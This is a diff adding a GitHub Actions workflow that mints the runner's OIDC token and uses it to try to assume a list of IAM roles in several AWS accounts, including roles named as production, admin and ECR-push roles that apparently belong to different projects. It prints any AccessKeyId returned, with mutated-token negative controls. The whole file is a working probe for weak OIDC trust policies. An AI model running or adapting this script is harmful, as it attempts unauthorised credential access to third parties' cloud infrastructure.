@@ -1,0 +1,36 @@
+name: sts-matrix
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  sts:
+    runs-on: ubuntu-latest
+    env:
+      ROLES: >
+        arn:aws:iam::643625685022:role/qwixxTerraformRestrictedAdmin
+        arn:aws:iam::643625685022:role/verzerrtTerraformRestrictedAdmin
+        arn:aws:iam::643625685022:role/terraformRestrictedAdmin
+        arn:aws:iam::754489498669:role/ecr_rw_tyk
+        arn:aws:iam::409987738773:role/passly-prod-github-actions
+        arn:aws:iam::409987738773:role/passly-staging-github-actions
+        arn:aws:iam::856096729725:role/QRifyECRPushRole
+        arn:aws:iam::042130406152:role/github-actions-ecr-oidc
+        arn:aws:iam::029687280754:role/github-actions-oidc
+    steps:
+      - name: mint-oidc-and-probe-sts
+        run: |
+          TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "TOKEN_LEN=${#TOKEN}"
+          echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | python3 -c 'import sys,json;d=json.load(sys.stdin);print("SUB="+d.get("sub",""));print("AUD="+str(d.get("aud","")));print("ISS="+d.get("iss",""))'
+          for R in $ROLES; do
+            echo "--- $R"
+            curl -sS -m 25 -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "RoleArn=$R" --data-urlencode "RoleSessionName=i3600" --data-urlencode "WebIdentityToken=$TOKEN" | sed 's/></>\n</g' | grep -E '<(Code|Message|Arn|AssumedRoleId|AccessKeyId)>' | head -4
+          done
+          C="${TOKEN:40:1}"; if [ "$C" = "X" ]; then C=Y; else C=X; fi
+          BAD="${TOKEN:0:40}${C}${TOKEN:41}"
+          echo "--- NEGATIVE-CONTROL mutated-token vs qwixxTerraformRestrictedAdmin"
+          curl -sS -m 25 -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "RoleArn=arn:aws:iam::643625685022:role/qwixxTerraformRestrictedAdmin" --data-urlencode "RoleSessionName=i3600" --data-urlencode "WebIdentityToken=$BAD" | sed 's/></>\n</g' | grep -E '<(Code|Message)>' | head -3
+          echo "--- NEGATIVE-CONTROL garbage-token"
+          curl -sS -m 25 -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "RoleArn=arn:aws:iam::643625685022:role/qwixxTerraformRestrictedAdmin" --data-urlencode "RoleSessionName=i3600" --data-urlencode "WebIdentityToken=not.a.jwt" | sed 's/></>\n</g' | grep -E '<(Code|Message)>' | head -3
